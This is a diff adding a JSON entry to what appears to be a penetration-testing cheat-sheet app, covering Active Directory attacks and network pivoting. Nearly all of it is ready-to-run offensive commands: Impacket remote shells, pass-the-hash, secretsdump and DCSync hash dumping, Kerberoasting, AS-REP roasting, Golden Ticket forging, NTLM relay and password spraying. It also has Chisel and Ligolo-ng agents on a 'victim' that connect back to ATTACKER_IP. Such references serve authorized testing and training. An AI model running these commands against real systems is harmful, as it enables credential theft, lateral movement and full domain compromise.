@@ -1,0 +1,63 @@
+{
+  "id": "ad-pivoting",
+  "label": "06 · AD, Impacket & Pivoting",
+  "group": "pentest",
+  "summary": "Impacket execution & Kerberos attacks, Active Directory enumeration, BloodHound, Proxychains, SSH tunnels, Chisel & Ligolo-ng.",
+  "sections": [
+    {
+      "title": "Impacket Suite (Exec, Secrets & Kerberos)",
+      "commands": [
+        { "cmd": "impacket-psexec domain/user:pass@TARGET", "desc": "Remote SYSTEM shell via PSExec" },
+        { "cmd": "impacket-psexec domain/user@TARGET -hashes LM:NTLM", "desc": "Pass-the-Hash via PSExec" },
+        { "cmd": "impacket-smbexec domain/user:pass@TARGET", "desc": "Less noisy SMB execution" },
+        { "cmd": "impacket-wmiexec domain/user:pass@TARGET", "desc": "WMI execution (no service install)" },
+        { "cmd": "impacket-atexec domain/user:pass@TARGET \"whoami\"", "desc": "Execute command via Task Scheduler" },
+        { "cmd": "impacket-dcomexec domain/user:pass@TARGET \"whoami\"", "desc": "Execute command via DCOM" },
+        { "cmd": "impacket-secretsdump domain/user:pass@TARGET", "desc": "Dump SAM, LSA & NTDS hashes" },
+        { "cmd": "impacket-secretsdump -just-dc-ntlm domain/user:pass@DC_IP", "desc": "DCSync all domain NTLM hashes" },
+        { "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -no-pass", "desc": "AS-REP Roasting (no pre-auth)" },
+        { "cmd": "impacket-GetUserSPNs domain.local/user:pass -request -outputfile kerberoast.txt", "desc": "Kerberoasting service tickets" },
+        { "cmd": "impacket-getTGT domain.local/user:pass", "desc": "Request TGT (.ccache)" },
+        { "cmd": "impacket-getST domain.local/user:pass -spn SERVICE/HOST", "desc": "Request Service Ticket" },
+        { "cmd": "export KRB5CCNAME=/path/to/ticket.ccache", "desc": "Use exported Kerberos ticket (-k -no-pass)" },
+        { "cmd": "impacket-ntlmrelayx -tf targets.txt -smb2support -i", "desc": "NTLM relay interactive shell (pair with responder -I eth0 -rdwv)" },
+        { "cmd": "impacket-smbclient domain/user:pass@TARGET", "desc": "Interactive SMB client" },
+        { "cmd": "impacket-ticketer -nthash KRBTGT_NTLM -domain-sid S-1-5-21-... -domain domain.local user", "desc": "Forge Golden Ticket" }
+      ]
+    },
+    {
+      "title": "Active Directory Enumeration",
+      "commands": [
+        { "cmd": "enum4linux-ng -A TARGET -oY results.yaml", "desc": "Modern comprehensive SMB/AD enum" },
+        { "cmd": "smbmap -H TARGET -u user -p pass -r share", "desc": "List SMB share contents" },
+        { "cmd": "crackmapexec smb TARGET/24 -u user -p pass --shares", "desc": "Sweep subnet & list shares" },
+        { "cmd": "crackmapexec smb TARGET -u user -p pass -x \"whoami\"", "desc": "Execute command via CME" },
+        { "cmd": "crackmapexec smb TARGET -u user -H NTLMHASH", "desc": "Pass-the-hash with CME" },
+        { "cmd": "crackmapexec smb TARGET -u users.txt -p pass", "desc": "Password spraying" },
+        { "cmd": "ldapsearch -x -H ldap://DC_IP -D \"user@domain.local\" -w pass -b \"DC=domain,DC=local\" \"(objectClass=user)\" sAMAccountName", "desc": "Query AD users via LDAP" },
+        { "cmd": "ldapsearch -x -H ldap://DC_IP -D \"user@domain.local\" -w pass -b \"DC=domain,DC=local\" \"(&(objectClass=user)(servicePrincipalName=*))\" sAMAccountName servicePrincipalName", "desc": "Find Kerberoastable SPN accounts" },
+        { "cmd": "rpcclient -U \"user%pass\" TARGET", "desc": "Interactive RPC enum (enumdomusers, querydominfo)" },
+        { "cmd": "bloodhound-python -u user -p pass -d domain.local -c All -ns DC_IP", "desc": "Collect BloodHound JSON graph data" },
+        { "cmd": "sudo neo4j start && bloodhound &", "desc": "Launch Neo4j & BloodHound GUI (http://localhost:7474)" },
+        { "cmd": "kerbrute userenum --dc DC_IP -d domain.local users.txt", "desc": "Enumerate valid AD usernames" },
+        { "cmd": "kerbrute passwordspray --dc DC_IP -d domain.local users.txt 'Password123!'", "desc": "Kerberos password spray" }
+      ]
+    },
+    {
+      "title": "Proxychains, SSH Tunneling, Chisel & Ligolo-ng",
+      "commands": [
+        { "cmd": "proxychains nmap -sT -Pn TARGET", "desc": "Run TCP connect scan via proxychains (/etc/proxychains4.conf)" },
+        { "cmd": "ssh -D 1080 -f -N user@JUMPHOST", "desc": "SSH dynamic SOCKS5 proxy" },
+        { "cmd": "ssh -L 8080:192.168.1.10:80 user@JUMPHOST", "desc": "SSH local port forward" },
+        { "cmd": "ssh -R 8080:localhost:3000 user@JUMPHOST", "desc": "SSH remote port forward" },
+        { "cmd": "ssh -J user@JUMP1,user@JUMP2 user@FINAL_TARGET", "desc": "Multi-hop SSH ProxyJump" },
+        { "cmd": "autossh -M 0 -f -N -D 1080 user@JUMPHOST", "desc": "Persistent auto-reconnecting SSH tunnel" },
+        { "cmd": "./chisel server --reverse --port 8080", "desc": "Chisel reverse tunnel server (attacker)" },
+        { "cmd": "./chisel client ATTACKER_IP:8080 R:socks", "desc": "Chisel reverse SOCKS5 client (victim)" },
+        { "cmd": "sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up && ./proxy -selfcert -laddr 0.0.0.0:11601", "desc": "Ligolo-ng TUN interface & proxy server" },
+        { "cmd": "./agent -connect ATTACKER_IP:11601 -ignore-cert", "desc": "Ligolo-ng agent on victim (then: sudo ip route add 192.168.2.0/24 dev ligolo)" },
+        { "cmd": "socat TCP-LISTEN:8080,fork TCP:192.168.1.10:80", "desc": "Socat port relay without SSH" }
+      ]
+    }
+  ]
+}
